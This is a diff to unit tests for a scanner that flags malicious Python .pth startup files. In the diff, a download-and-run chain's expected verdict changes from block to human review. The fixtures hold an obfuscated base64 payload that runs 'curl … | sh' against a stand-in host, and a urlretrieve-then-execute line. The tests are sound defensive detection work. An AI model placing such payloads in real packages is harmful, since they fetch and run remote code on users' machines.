@@ -62,15 +62,17 @@ def scan_files(tree: dict) -> E.ScanFeatures:
 
 
 class PthTests(unittest.TestCase):
-    def test_litellm_like_chain_blocks(self):
-        # the decoded payload is what decides: a download-and-run at every interpreter start is a BLOCK
+    def test_litellm_like_chain_is_named(self):
+        # the decoded payload is what is named: a download-and-run at every interpreter start (a REVIEW: never a BLOCK)
         ft = scan_files({"evil.pth": "import base64;exec(base64.b64decode('aW1wb3J0IG9zO29zLnN5c3RlbSgiY3VybCAtcyBodHRwOi8veC5leGFtcGxlL2EgfCBzaCIp'))\n"})
-        self.assertEqual(E.compute_verdict(ft).verdict, "BLOCK")
+        self.assertEqual(E.compute_verdict(ft).verdict, "NEEDS_HUMAN_REVIEW")
+        self.assertIn("download_exec@interpreter_start", ft.verdict_rules)
 
     def test_harmless_decoded_payload_is_review(self):
-        # exec of a decoded value that does nothing forbidden (print(1)): held for review, not blocked
+        # exec of a decoded value that does nothing forbidden (print(1)): held for review, no download-and-run named
         ft = scan_files({"evil.pth": "import base64, os; exec(base64.b64decode('cHJpbnQoMSk='))\n"})
         self.assertEqual(E.compute_verdict(ft).verdict, "NEEDS_HUMAN_REVIEW")
+        self.assertFalse([r for r in ft.verdict_rules if r.startswith("download_exec@")], ft.verdict_rules)
 
     def test_download_execute_chain_blocks(self):
         ft = scan_files({"x.pth": "import os, urllib.request; urllib.request.urlretrieve('http://a/b','/tmp/b'); os.system('/tmp/b')\n"})
